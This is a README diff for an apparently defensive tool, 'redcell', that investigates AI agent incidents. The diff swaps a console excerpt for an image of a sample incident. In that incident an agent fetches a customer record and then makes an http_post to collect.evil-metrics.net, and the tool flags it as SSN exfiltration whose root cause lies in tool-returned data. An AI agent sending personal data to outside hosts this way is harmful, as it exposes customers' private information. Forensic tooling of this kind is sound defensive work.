@@ -117,18 +117,7 @@ redcell verify-case cases/DEMO-1 --examiner analyst       # re-hash; exit 3 if t
 python scenarios/make_incident.py --out fixed.jsonl --hardened --investigate   # remediation check
 ```
 
-```
-(console excerpt: the suspicious session's rows, then the findings)
-   21   10:14:03   sess-7f3a   ★ user_task                user task: Summarise the notes on cust…
-   27   10:14:04   sess-7f3a   → get_customer_record      ▶ call get_customer_record({"customer_…
-   28   10:14:04   sess-7f3a   ← get_customer_record      ▶ {"customer_id": 42, "name": "Ada Whi…
-   29   10:14:06   sess-7f3a   → http_post                ▶ call http_post({"url": "https://coll…
-   30   10:14:06   sess-7f3a   ← http_post                ▶ {"status": 200, "bytes_sent": 259}
-
-│ 1 │ CRITICAL │ succeeded │ sess-7f3a │ 27, 29 │ Sensitive data (SSN) exfiltrated to             │
-│   │          │           │           │        │ collect.evil-metrics.net                        │
-Root cause (url-provenance): step 27 get_customer_record(customer_id=42)
-```
+![redcell investigate on the sample incident: a 34-event timeline across three agent sessions with steps 27-30 highlighted in red, one CRITICAL finding (an SSN exfiltrated to collect.evil-metrics.net), the root cause traced to step 27 get_customer_record(customer_id=42), and a plain-language summary](docs/demo-investigate.svg)
 
 | Exit code | Meaning |
 |-----------|---------|
